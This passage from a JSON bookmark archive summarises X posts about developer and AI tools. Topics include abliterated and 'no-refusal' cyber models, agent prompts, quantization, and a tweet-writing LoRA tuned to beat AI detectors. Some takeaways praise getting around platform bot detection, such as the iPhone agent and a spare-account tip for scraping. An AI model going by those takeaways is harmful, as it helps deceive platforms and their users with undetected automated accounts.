+    "engagement": "33 replies · 32 reposts · 357 likes · 403 bookmarks · 63.3K views",
+    "essence": "Venkatesh Dhongadi built Skye after his mother was stuck at BLR airport with no delay updates. Gate screens do not show if a plane is still 200 miles away or on the taxiway. Skye shows eight Indian airports live in 3D, with real traffic, live weather and 60 NM and 250 NM radar. The airports are BLR, DEL, BOM, HYD, MAA, CCU, COK and AMD. In the thread, he explains the backend. It merges the free community ADS-B feeds from adsb.fi, adsb.lol and OpenSky by aircraft ICAO hex. It classifies the flight phase as parked, taxi, takeoff or cruise. It tracks parked gates from OpenStreetMap airport layouts and adds live METAR weather. He has not decided on open source and plans a thread about the build. Readers praise it. One reader shares a similar tool for SFO (tinysfo.com).",
+    "summary": "A good model for a data-merge side project with a clear user need. The ADS-B sources are free to use for your own version.",
+    "productLinks": [
+      "https://skyelive.netlify.app/",
+      "https://adsb.fi/",
+      "https://adsb.lol/",
+      "https://tinysfo.com/"
+    ],
+    "topicTags": [
+      "side-project",
+      "ads-b",
+      "aviation",
+      "3d",
+      "india"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-467",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Open-weight coding models",
+    "title": "OrcaCyber Flint 1.1: abliterated 39.8B MoE coding-agent weights, taken down the same day",
+    "author": "OrcaCyber",
+    "date": "2026-12-03",
+    "url": "https://x.com/OrcaCyberHQ/status/2128505308486189565",
+    "engagement": "8 replies · 16 reposts · 145 likes · 119 bookmarks · 12.5K views",
+    "essence": "OrcaCyber announces abliterated (uncensored) weights for Flint 1.1. It is a 39.8B MoE model with 2.5B active parameters and a 262K context. The post lists the benchmark results of the original model. SWE-bench Pro v2 is 91.5% and SWE-bench Verified is 76.6%. Terminal-Bench 2.1 is 64.5%, MCP-Atlas is 44.2% to 66.8%, and Claude Code task completion is 67% to 93.5%. It claims no significant loss on general reasoning tests for the abliterated checkpoint. The weights come in BF16, MLX and GGUF builds under Apache 2.0, built for coding agents. The self-thread links the MLX and GGUF repos and credits eval data to Recursive. Replies are spam and unrelated news. Another post from OrcaRouter on the same day says it took the abliterated weights down. The Hugging Face page still answered when checked, but treat the weights as withdrawn.",
+    "summary": "The benchmark numbers come from the vendor and no one checked them. The weights were withdrawn, so do not plan work around them.",
+    "productLinks": [
+      "https://huggingface.co/orcarouter/Flint-v1.1-abliterated"
+    ],
+    "topicTags": [
+      "open-weights",
+      "moe",
+      "abliterated",
+      "coding-agents",
+      "orcacyber"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-468",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent goal prompts",
+    "title": "A /goal prompt that makes an agent swarm cut your app's network bytes by 50%",
+    "author": "Patrick C Toulme",
+    "date": "2026-12-01",
+    "url": "https://x.com/PatrickToulme/status/2127833137883312497",
+    "engagement": "26 replies · 24 reposts · 563 likes · 836 bookmarks · 24.6K views",
+    "essence": "Patrick Toulme says one of the best ways to make an app or site faster is to move fewer bytes over the wire. He shares a personal prompt for Gemini Neon in Antigravity: '/goal Use a swarm to minimize the total number of bytes sent and received by my application over the wire. Aim for 50% reduction and make PRs as you go.' In the thread, he says Neon is smart enough to cut bytes without removing features, and that he always uses a swarm now. Replies report tests. One user added a before and after benchmark for each PR and screenshots on the PRs. Another ran a first audit on a hobby project. One reader warns that a swarm that chases fewer bytes can cut features you wanted, so add guardrails. Another asks when a swarm is better than one agent, to save quota.",
+    "summary": "A one-line goal that you can run on any web app. Add a rule to keep features, and review every PR.",
+    "productLinks": [],
+    "topicTags": [
+      "prompts",
+      "web-performance",
+      "agent-swarm",
+      "antigravity",
+      "goal"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-469",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Claude Code hooks",
+    "title": "hookc: one C binary cuts Claude Code hook time from 251 ms to 4 ms",
+    "author": "A",
+    "date": "2026-12-03",
+    "url": "https://x.com/dreamyskyline/status/2128539761963098374",
+    "engagement": "35 replies · 67 reposts · 1,684 likes · 2,700 bookmarks · 148.5K views",
+    "essence": "The post says you can save about 250 ms on each Claude Code bash call. Replace the Python PreToolUse and PostToolUse hooks with one compiled C binary: 251 ms falls to 4 ms on Linux and 2.3 ms on Mac, with the same safety checks. Three more fixes did the rest. Split the session-start checks onto a small cache (5.3 s to 220 ms). Use VACUUM INTO and zstd for SQLite backups, and gate parallel builds on Linux CPU pressure (PSI above 40%). Strip boilerplate from subagent worktree CLAUDE.md files (15.7 KB to 195 B). The self-thread publishes the repo, hookc. It works with your current hooks and gives a bench for settings.json. The GitHub page calls it a native gate that skips the real hook when a call cannot match. It supports Claude Code, Codex CLI, Gemini CLI, Cursor and Antigravity. One reader measured Node hooks at about 66 ms, and 62 ms of that was Node startup.",
+    "summary": "Hook start-up time adds up over thousands of tool calls. Measure your own hooks first, then try the gate.",
+    "productLinks": [
+      "https://github.com/abhaymettu/hookc",
+      "https://code.claude.com/docs/en/hooks"
+    ],
+    "topicTags": [
+      "claude-code",
+      "hooks",
+      "performance",
+      "c",
+      "sqlite"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-470",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Cyber models",
+    "title": "Silk Compute's Ergo 1.0 Cyber: a sponsored claim of a no-refusal model that beats Opus 5",
+    "author": "Alan",
+    "date": "2026-12-02",
+    "url": "https://x.com/alannnfx/status/2128215919084343528",
+    "engagement": "15 replies · 9 reposts · 241 likes · 226 bookmarks · 23.6K views",
+    "essence": "Alan promotes Ergo 1.0 Cyber on Silk Compute with the line 'a cyber model that beats Claude Opus 5 and never refuses'. The post carries the X paid partnership label. It quotes the vendor. The vendor claims 45% more pentest labs solved than Claude Opus 5 and 74.2% on agentic coding (above Opus 5.5). It also claims zero refusals and a price of $1 input and $3 output. The Silk Compute site sells abliterated (uncensored) Kimi, DeepSeek and GLM models. It serves them through OpenAI and Anthropic compatible APIs for security, red team and trust and safety work. Replies doubt the claim. One reader says no refusal does not mean cyber skill and asks if the model had post-training. Another says zero refusals makes it dangerous. No independent test is in the thread.",
+    "summary": "All numbers come from a vendor and a paid post. Treat them as marketing until a third party repeats the tests.",
+    "productLinks": [
+      "https://silkcompute.com/"
+    ],
+    "topicTags": [
+      "cyber-model",
+      "pentest",
+      "abliterated",
+      "silk-compute",
+      "sponsored"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-471",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Cyber models",
+    "title": "OrcaRouter pulls its abliterated weights and opens OrcaCyber Ergo 1.0 by API for verified researchers",
+    "author": "OrcaRouter 🐳",
+    "date": "2026-12-03",
+    "url": "https://x.com/OrcaRouter/status/2128400686367010888",
+    "engagement": "19 replies · 15 reposts · 105 likes · 61 bookmarks · 45.7K views",
+    "essence": "OrcaRouter says it had to take down its abliterated weights, so the cyber post-trained model is now API only. The model is OrcaCyber Ergo 1.0, called Amazon's frontier intelligence with cyber post-training. It is not fully abliterated or uncensored. It is for security research by verified researchers. The OrcaRouter page lists a 1M context, $1.50 input and $4.50 output per 1M tokens, and an OpenAI SDK drop-in API. OrcaCyber's quoted post says 'the weights are gone, the research continues'. Replies are angry. Readers ask who forced the takedown and want the weights back. One reader needs local GGUF files for offline red team work. This post explains why the Flint 1.1 weights are no longer a safe download.",
+    "summary": "The open weights are gone and access now needs verification. Plan for an API, not a local model.",
+    "productLinks": [
+      "https://www.orcarouter.ai/models/orca/orcacyber-ergo-1.0"
+    ],
+    "topicTags": [
+      "orcarouter",
+      "takedown",
+      "cyber-model",
+      "api",
+      "open-weights"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-472",
+    "platform": "Twitter",
+    "category": "Startups, Product & Marketing",
+    "subcategory": "SEO",
+    "title": "SEO reminder: list your brand profiles under sameAs in Organization schema to help Google find your entity",
+    "author": "Taras",
+    "date": "2026-12-02",
+    "url": "https://x.com/tarasshyn/status/2128204729679233100",
+    "engagement": "16 replies · 24 reposts · 629 likes · 1,306 bookmarks · 53.2K views",
+    "essence": "Taras tells you to put a list of profile links in the sameAs field of your Organization schema. He says it helps Google establish your entity and your KGMID (Knowledge Graph machine ID). The list of links is in an image, so read the image for the exact sites. Replies give practical views. One SEO says it is a slow burn, but once Google knows a brand across the web, it gives a boost. Another added Crunchbase and Slashdot last month and asks if Wikidata moved the result. A law-firm SEO attaches every profile, such as Avvo, Justia and FindLaw, to build authority on high-ranking sites. One reader asks if it really works. No reply shows measured proof.",
+    "summary": "A cheap schema change that takes minutes. Add the profile URLs you own, then check if your brand panel changes.",
+    "productLinks": [],
+    "topicTags": [
+      "seo",
+      "schema-org",
+      "sameas",
+      "knowledge-graph",
+      "entity"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-473",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Agent-first 3D tools",
+    "title": "Forma (now Sculta): a Rust rewrite of Blender modeling for agents, about 1.7 MB and 77x faster",
+    "author": "꙲",
+    "date": "2026-12-02",
+    "url": "https://x.com/WrongNebula/status/2128203228391395390",
+    "engagement": "329 replies · 966 reposts · 8,809 likes · 12.6K bookmarks · 1.3M views",
+    "essence": "WrongNebula says he rewrote Blender in Rust at 1.1 MB, 800x smaller. He claims it is 77x faster, uses 100x less RAM and saves up to 15.5x tokens. Agents made it for agents. It is open source and includes a skill.md. In the thread, he says it covers modeling only and that a headless rendering rewrite comes next. A demo used Forma and Gemini 4 Neon (medium) for $1.54 (2,051,709 tokens) in 9 minutes. He estimates savings of $3.76 against Blender MCP or CLI. The repo README now names the tool Sculta. It lists about 1.7 MB native and a cold start of 15.3 ms against 1,306.8 ms for headless Blender. These are the author's own benchmarks. Ryan Florence's agent tried it in a game and said to keep Blender, because Forma builds simple, hard-edged props from a short script. One reader dislikes AI rewrites of open-source tools.",
+    "summary": "A narrow tool, not a Blender replacement. It suits agents that build simple hard-surface props with few tokens.",
+    "productLinks": [
+      "https://github.com/wrong-nebula/forma"
+    ],
+    "topicTags": [
+      "blender",
+      "rust",
+      "3d",
+      "agents",
+      "mcp"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "video"
+  },
+  {
+    "uid": "X-474",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Local fine-tuning",
+    "title": "Retrain a tweet-writer LoRA for $2 on Tinker, then run it locally with Ollama at 27 tok/s",
+    "author": "Nikhil R",
+    "date": "2026-12-02",
+    "url": "https://x.com/rnikhilcom/status/2128147443107946673",
+    "engagement": "9 replies · 6 reposts · 166 likes · 239 bookmarks · 8,996 views",
+    "essence": "Jacob Posel's team trained a 3.4B Inkling-2-Mini LoRA on Tinker to write tweets, but the weights were not open. Nikhil R retrained it on Tinker for $2 and merged the LoRA. He made a GGUF and ran it on his Mac with Ollama at about 27 tok/s. A blog post explains how he retrained and merged it, and how to talk to the model, which is not a chatbot. He uploaded only the Q8_0 file (27.8 GB, needs 32 GB or more RAM). He did not want low-bit quants to lose the voice. On 71 unseen test prompts, his model gave 58 clean outputs and the original gave 62. His tweets are slightly longer and sometimes wrong on a fact. One reply tested other builds on a 16 GB M4. A 9.14 GB Q2_K_XL file ran at 18.5 tok/s. An 11.66 GB file ran out of Metal memory.",
+    "summary": "A cheap recipe to clone a closed fine-tune: retrain on your own data, merge the LoRA and convert to GGUF.",
+    "productLinks": [
+      "https://huggingface.co/rnikhilcom/Inkling-2-Mini-tweet-writer-GGUF",
+      "https://rnikhil.com/2026/12/02/playing-with-inkling-mini"
+    ],
+    "topicTags": [
+      "lora",
+      "gguf",
+      "ollama",
+      "tinker",
+      "fine-tuning"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-475",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "PR workflow",
+    "title": "Ready Board: a macOS menu bar app that shows which of your PRs can be merged",
+    "author": "Clarence",
+    "date": "2026-12-02",
+    "url": "https://x.com/th_clarence/status/2128067868655050828",
+    "engagement": "8 replies · 1 repost · 47 likes · 21 bookmarks · 2,222 views",
+    "essence": "Clarence made a menu bar app that shows which of his pull requests are ready to merge. It is open source. He says you can fork it and send it to your agent to customize it. The GitHub README says a Cloudflare Worker rebuilds the board on each GitHub pull request, review or check event, and once each minute. The menu bar app and a web page read that board. Fixed rules sort the PRs, with no AI. The tabs are Ready, Share, Pre-check and Drafts, and they handle Devin PRs as well. The replies add no detail. Two replies are unrelated posts.",
+    "summary": "A small, rule-based board for review status. Fork it if you want a merge queue in your menu bar.",
+    "productLinks": [
+      "https://github.com/theodorusclarence/readyboard"
+    ],
+    "topicTags": [
+      "menu-bar",
+      "pull-requests",
+      "cloudflare-workers",
+      "github",
+      "macos"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": "video"
+  },
+  {
+    "uid": "X-476",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "CI speed",
+    "title": "setup-eatmydata: one GitHub Actions line that makes fsync a no-op for faster database tests",
+    "author": "Daniel Lockyer",
+    "date": "2026-12-02",
+    "url": "https://x.com/DanielLockyer/status/2128085519448117722",
+    "engagement": "13 replies · 7 reposts · 135 likes · 204 bookmarks · 20.2K views",
+    "essence": "Daniel Lockyer releases setup-eatmydata, a one-line speedup for write-heavy GitHub Actions jobs. The action installs eatmydata and makes fsync() and related calls no-ops for the rest of the job. You lose durability, but CI runners are thrown away. He claims SQLite inserts are 7x faster, MySQL 3x and Postgres migrations 2x. The README has three scopes: env sets LD_PRELOAD for later steps, system writes /etc/ld.so.preload and outlives the job on self-hosted runners, and none only installs it. Replies warn about limits. One says it hides durability bugs and fsync error handling. Another asks about tests that kill the database in the middle of a write. The author says not to use it for that case.",
+    "summary": "Use it on throwaway CI jobs with slow database tests. Do not use it on jobs that test crash recovery or durability.",
+    "productLinks": [
+      "https://github.com/lockyer-labs/setup-eatmydata"
+    ],
+    "topicTags": [
+      "github-actions",
+      "ci",
+      "fsync",
+      "sqlite",
+      "postgres"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-477",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Apple Neural Engine",
+    "title": "ane-native: run models on the Apple Neural Engine from C and C++, 43% faster than CoreML",
+    "author": "Paolo",
+    "date": "2026-12-01",
+    "url": "https://x.com/paoloanzn/status/2127807913230209418",
+    "engagement": "50 replies · 153 reposts · 1,583 likes · 1,152 bookmarks · 63.8K views",
+    "essence": "Paolo open sources ane-native. He says the work of gpt-6.2 astra fully unlocked the Apple Neural Engine. You can run model inference on it from C and C++ code without Apple's CoreML framework. He claims it is 43% faster than the same implementation on CoreML. He says the team reverse-engineered the full undocumented ANE system API into a library. In the thread, he says you do not run LLMs on it, because the ANE is made for efficient inference of small models. He also built a scratch research compiler for it. Replies add work. One reader builds a verified optimizing compiler for the ANE (aurora-silicon/vane). Another added speech transcription in a pull request. Two readers ask if it is within Apple's terms and if he used Ghidra. The post does not answer the terms question.",
+    "summary": "A direct path to the ANE for small models. It uses undocumented APIs, so expect breaks on OS updates and check the terms.",
+    "productLinks": [
+      "https://github.com/paoloanzn/ane-native",
+      "https://github.com/aurora-silicon/vane"
+    ],
+    "topicTags": [
+      "apple-neural-engine",
+      "reverse-engineering",
+      "coreml",
+      "c",
+      "on-device-ai"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "video"
+  },
+  {
+    "uid": "X-478",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Quantization",
+    "title": "Ora's GGUF cuts Inkling-2-Mini from 18.9 GB to 8.4 GB and keeps 97.9% of accuracy",
+    "author": "Ora Computing",
+    "date": "2026-12-01",
+    "url": "https://x.com/oracomputing/status/2127695420914532806",
+    "engagement": "65 replies · 222 reposts · 2,624 likes · 2,524 bookmarks · 124K views",
+    "essence": "Ora Computing compressed Thinking Machines' Inkling-2-Mini (26B MoE) from 18.9 GB to 8.4 GB and keeps 97.9% of its benchmark accuracy. A smaller 7.8 GB version keeps 96.3%. Both run in llama.cpp, with vision. Against Unsloth GGUF files of the same size, Ora scores 97.9% against 95.2% and 96.3% against 93.2%. The largest gain is multi-turn tool calling, at 5.8 points. A KL divergence test shows the Ora output is closer to the original on 76% and 77% of replies. The method gives more bits to the layers that suffer most, inside a fixed file size. It then fine-tunes the quantization scales to match the original. The thread advises reasoning 'none' as a default, and 0.6 for harder tasks. A reply notes that the card defaults reasoning_effort to 0.9, that the vision file adds 642 MB and that vision is not tested. Another reader asks about the ISTA-DASLab IQ3_S file.",
+    "summary": "A strong small build for local use. Test it on your own tasks, because the benchmarks come from the maker.",
+    "productLinks": [
+      "https://huggingface.co/oracomputing/Inkling-2-Mini-Ora-GGUF"
+    ],
+    "topicTags": [
+      "quantization",
+      "gguf",
+      "llama-cpp",
+      "inkling-2-mini",
+      "moe"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-479",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Fine-tuning skills",
+    "title": "A SKILL.md repo that lets your coding agent fine-tune Inkling 2 Mini on Tinker",
+    "author": "Migel Tissera",
+    "date": "2026-11-30",
+    "url": "https://x.com/migtissera/status/2127486213879947518",
+    "engagement": "6 replies · 17 reposts · 223 likes · 325 bookmarks · 10.1K views",
+    "essence": "Migel Tissera shares a skill repo, drost-ai/finetune-inkling-2-mini, that lets a coding agent fine-tune Inkling 2 Mini. You import it to your agent. The repo has a SKILL.md file, Python scripts and a requirements.txt file. He calls it a proven recipe that made his Tess-4.5 Inkling-2-Mini model. In the thread, he says you fine-tune on Tinker, which is free now. Even when it is paid, he says a fine-tune costs less than $50. The training runs on the Tinker service. One reader praises the idea that the agent can pick up the skill and start a fine-tune. Another reader asks if a MacBook is enough, and the capture shows no answer. Three replies are unrelated model release ads.",
+    "summary": "A packaged recipe for cheap fine-tunes. Tinker is free for now, so the price can change.",
+    "productLinks": [
+      "https://github.com/drost-ai/finetune-inkling-2-mini"
+    ],
+    "topicTags": [
+      "fine-tuning",
+      "skills",
+      "tinker",
+      "inkling-2-mini",
+      "agents"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-480",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Style fine-tuning",
+    "title": "A $0 LoRA on Tinker writes tweets that beat Opus 5.5 on sounding human, graded by an AI detector",
+    "author": "Jacob Posel",
+    "date": "2026-11-30",
+    "url": "https://x.com/jacob_posel/status/2127470258923712881",
+    "engagement": "417 replies · 522 reposts · 8,750 likes · 12.1K bookmarks · 869.1K views",
+    "essence": "Jacob Posel asks if you can train a model to tweet better. His team trained a 3.4B Inkling-2-Mini LoRA for $0 on Tinker. The data had 619 real human tweets from 64 accounts. A local judge of three open-source AI detectors (92.6% AUC) and a logic gate graded the output. He says it beats Opus 5.5 10 out of 10 on sounding human, with no 'not X, it's Y' AI slop. The model wrote the post itself. The links give the model, the training data and a methodology file on Hugging Face. Replies worry about bots. Readers ask him not to publish the weights, because LLM replies fill every reply section. Others say the output is still too perfect and needs contractions and spelling mistakes. One reader asks why he used so few tweets. Another entry in this vault retrained the model for $2.",
+    "summary": "A cheap recipe for a style model and an AI-detector reward. Think about the bot risk before you ship it.",
+    "productLinks": [
+      "https://huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5",
+      "https://huggingface.co/datasets/poseljacob/tweet-human-vs-ai-v5",
+      "https://huggingface.co/poseljacob/Inkling-2-Mini-tweet-v5/blob/main/METHODOLOGY.md"
+    ],
+    "topicTags": [
+      "lora",
+      "tinker",
+      "ai-detection",
+      "writing-style",
+      "fine-tuning"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-481",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent repo hardening",
+    "title": "Architectural hardening prompt: shared primitives, explicit state machines and Lean or TLA+ proofs",
+    "author": "Hugo Montenegro",
+    "date": "2026-11-28",
+    "url": "https://x.com/uwwgo/status/2126620868000276729",
+    "engagement": "22 replies · 30 reposts · 879 likes · 1,835 bookmarks · 55.6K views",
+    "essence": "Hugo Montenegro says many people share the implicit state machines prompt, and he goes further. He adds formal verification with Lean and TLA+. He tells you to give the prompt to Gemini Neon at xhigh effort and let it run over your codebase. The full text is in the thread. The prompt tells the agent to reduce architectural entropy. It must lift duplicated logic into shared primitives, make implicit state machines explicit and typed, and push I/O to the edges (functional core, imperative shell). It must fix concurrency and lifecycle races, add machine-checked invariants (TLA+, Lean 4, property and chaos tests, CI ratchets), delete dead code and speed up tests and CI. It works in an isolated git worktree without a break to behavior. One reply points to vibestack.fun, which turns TLA+ machines into TypeScript interfaces and Dafny logic. Readers joke that xhigh effort costs a lot.",
+    "summary": "A heavy one-shot prompt for a full refactor with proofs. Run it in a worktree and review every change.",
+    "productLinks": [
+      "https://vibestack.fun/"
+    ],
+    "topicTags": [
+      "prompts",
+      "formal-verification",
+      "tla-plus",
+      "lean",
+      "refactoring"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-482",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Agent bug finding",
+    "title": "Ask an agent to find implicit state machines, map them and model them in TLA+: 10+ bugs found",
+    "author": "Anton Zolotov",
+    "date": "2026-11-24",
+    "url": "https://x.com/azolotov/status/2125273542568853615",
+    "engagement": "22 replies · 28 reposts · 717 likes · 1,657 bookmarks · 230.7K views",
+    "essence": "Anton Zolotov heard Tobi Lütke suggest this on a podcast with David Senra. Ask AI to find the implicit state machines in a codebase, map the states and transitions and build a TLA model to find bugs. Anton asked an agent to fetch the episode and turn that part into a skill. The skill found more than 10 bugs. The codebase has over 3,000 commits, AI wrote it from the start, and agentic review checks each change. He says the skill found bugs that the AI review had not found. When readers asked for the skill, he gave the prompt that he sent to the agent while he washed dishes: download the episode, transcribe it, find the section, turn it into a skill and try it on 3 repos. Replies doubt the claim. One says AI finds 10+ bugs for any prompt. Another asks if 'find me bugs' also works.",
+    "summary": "The method is cheap to copy: make the agent build the skill from the source talk. Compare it with a plain bug-hunt prompt to see the real gain.",
+    "productLinks": [
+      "https://youtu.be/w0oOxs0WKNk?t=2557"
+    ],
+    "topicTags": [
+      "tla-plus",
+      "state-machines",
+      "skills",
+      "bug-finding",
+      "agents"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-483",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Phone agents",
+    "title": "Manina: an agent that uses a real iPhone through an ESP32 keyboard and mouse (open source)",
+    "author": "Henry",
+    "date": "2026-11-29",
+    "url": "https://x.com/iamhenryyuan/status/2126919693122617661",
+    "engagement": "2 replies · 8 reposts · 110 likes · 252 bookmarks · 5,090 views",
+    "essence": "Henry replies in a thread about browser agents. He says to skip the browser. His agent runs on a real iPhone with its real apps, so nothing needs a disguise. A small ESP32 board works as the keyboard and mouse. It runs on a 4B model that he trained himself, mixed with frontier models. The bookmarked follow-up gives the links: the open-source repo onehumanbeing/esp32-iphone-agent and the TestFlight page at manina.ai. He says the project has 5,400+ stars and 2,100+ beta testers. In a reply, he says Android is also supported but not open source yet, and that he focuses on iOS now. The thread has no other replies in the capture.",
+    "summary": "A hardware route around bot detection: the agent acts as a human on a real device. Read the repo for the exact ESP32 setup.",
+    "productLinks": [
+      "https://github.com/onehumanbeing/esp32-iphone-agent",
+      "https://manina.ai/"
+    ],
+    "topicTags": [
+      "phone-agent",
+      "esp32",
+      "ios",
+      "hardware",
+      "open-source"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-484",
+    "platform": "Twitter",
+    "category": "Startups, Product & Marketing",
+    "subcategory": "AEO and GEO",
+    "title": "An AEO checklist of about 60 tasks to win answers in ChatGPT, Claude, Gemini and Perplexity",
+    "author": "jam",
+    "date": "2026-11-27",
+    "url": "https://x.com/spreadjam/status/2126441489412808894",
+    "engagement": "258 replies · 202 reposts · 2,806 likes · 10.2K bookmarks · 1.1M views",
+    "essence": "The post answers 'we can handle AEO ourselves' with a long task list. Find what buyers ask ChatGPT. Pull questions from sales calls, support tickets and Reddit. Run hundreds of questions across ChatGPT, Claude, Gemini, Perplexity and Google AI, and compare API answers with the consumer apps. Test other countries. Track mentions, citations and recommendations separately, and compute share of voice. Save every URL that AI cites and find the domains that dominate your niche. Fix crawler blocks in robots.txt and Cloudflare, make pages work without JavaScript, check server logs for AI bots, and keep pricing readable by crawlers. Write honest comparisons and publish original data. A devtool section tests if coding agents can install your SDK from the docs alone. The author ends with a pitch for spreadjam.com. Many replies paste the list into an agent.",
+    "summary": "A useful audit list, but also an ad for a paid tool. Use it as a checklist and decide which tasks to run yourself.",
+    "productLinks": [
+      "https://spreadjam.com/"
+    ],
+    "topicTags": [
+      "aeo",
+      "geo",
+      "seo",
+      "ai-search",
+      "checklist"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-485",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Code review skills",
+    "title": "Warp open-sources /merge-risk: score a PR on alignment, impact, verification, rollback cost and error detection",
+    "author": "Ben Holmes",
+    "date": "2026-11-27",
+    "url": "https://x.com/BHolmesDev/status/2126300774732906839",
+    "engagement": "19 replies · 22 reposts · 512 likes · 1,051 bookmarks · 43.1K views",
+    "essence": "Ben Holmes (Warp) open-sources /merge-risk and quotes sathvik, who describes the idea. Use a risk analysis on every PR to decide how deeply to read it, instead of a normal review. The warp.dev page says to run the skill on any pull request to rate alignment, impact, verification, rollback cost and error detection. The page shows results such as 'Alignment good: matches the issue and PR description.' In the thread, Ben says the skill is about two weeks old. He says it cites Matt Pocock's PR skill as inspiration, mainly for blast radius. A reader asks why the skill metadata names Matt Pocock as the author. Others like it. One says merge risk is the sort order that review queues need. One reader found it funny to make a landing page for a markdown file.",
+    "summary": "A reusable way to rank PRs by risk and focus review time. Try it with your review queue.",
+    "productLinks": [
+      "https://warp.dev/merge-risk"
+    ],
+    "topicTags": [
+      "merge-risk",
+      "code-review",
+      "skills",
+      "warp",
+      "pull-requests"
+    ],
+    "worthFollowUp": "medium",
+    "hasMedia": "image"
+  },
+  {
+    "uid": "X-486",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Agent research tools",
+    "title": "rsrc: a CLI and agent skill that lets agents read X, Reddit, Hacker News, YouTube and more",
+    "author": "Samuel Zhang",
+    "date": "2026-11-27",
+    "url": "https://x.com/samuelxzhang/status/2126342689159344501",
+    "engagement": "63 replies · 98 reposts · 1,634 likes · 2,391 bookmarks · 117.1K views",
+    "essence": "Samuel Zhang introduces rsrc, a free and open-source CLI and agent skill. It lets agents read X, Reddit and five other sites that web search covers poorly. The README lists X, Reddit, Hacker News, YouTube and four more sources. Each command prints one JSON object with the text, author, date and engagement of each item. Install it with uv tool install research-sources. It needs Python 3.11 or newer and no API keys, but X search, Reddit search and TikTok need your own session. The README claims that most lookups take less than a second. It says rsrc is 2 to 12 times faster than Agent-Reach on X and Reddit. It also reports no false success in 264 test runs. Replies ask how it passes the X API and the Reddit bot block. One reader warns that you can get your X account suspended if you use it with that account.",
+    "summary": "A handy research layer for agents. Use a spare account for the sources that need a session.",
+    "productLinks": [
+      "https://github.com/SamuelZ12/research-sources"
+    ],
+    "topicTags": [
+      "agent-skill",
+      "cli",
+      "research",
+      "reddit",
+      "hacker-news"
+    ],
+    "worthFollowUp": "high",
+    "hasMedia": "video"
+  },
+  {
+    "uid": "X-487",
+    "platform": "Twitter",
+    "category": "Dev Tools & Productivity",
+    "subcategory": "Messaging for agents",
+    "title": "Kapso: WhatsApp numbers for agents with two commands (a paid ad from June)",
+    "author": "Kapso",
+    "date": "2026-06-17",
+    "url": "https://x.com/kapso_com/status/2067287959615709213",
+    "engagement": "186 replies · 309 reposts · 2,295 likes · 1,684 bookmarks · 12.5M views",
+    "essence": "Kapso posted this ad on 17 Jun 2026. The link carries paid social tags. The text is: 'WhatsApp numbers for agents. npm install -g @kapso/cli, kapso setup. Done, your agent has WhatsApp.' The Kapso site says it is the fastest way to add official WhatsApp to a product. It lists a connection in 2 minutes, more than 60,000 developers, and routes for Codex, Claude Code, MCP and CLI. The ad reached 12.5M views. Replies praise the two-command setup. Two replies make the same complaint: the writer wants the agent to use his own WhatsApp, not a new number. One reader says another tool is better. Two replies are bot-style comments.",
+    "summary": "A fast way to give an agent its own WhatsApp number. It is an ad, so check pricing and WhatsApp business rules first.",
+    "productLinks": [
+      "https://kapso.com/"
+    ],
+    "topicTags": [
+      "whatsapp",
+      "agents",
+      "cli",
+      "kapso",
+      "messaging"
+    ],
+    "worthFollowUp": "low",
+    "hasMedia": ""
+  },
+  {
+    "uid": "X-488",
+    "platform": "Twitter",
+    "category": "AI & LLM",
+    "subcategory": "Code-made video",
+    "title": "Opus Creates: a prompt that makes a coding agent produce a 55-second film about itself in pure code",
+    "author": "Rez",
+    "date": "2026-11-26",
+    "url": "https://x.com/RezAIT00/status/2125767279900328055",
+    "engagement": "3 replies · 60 likes · 100 bookmarks · 7,840 views",
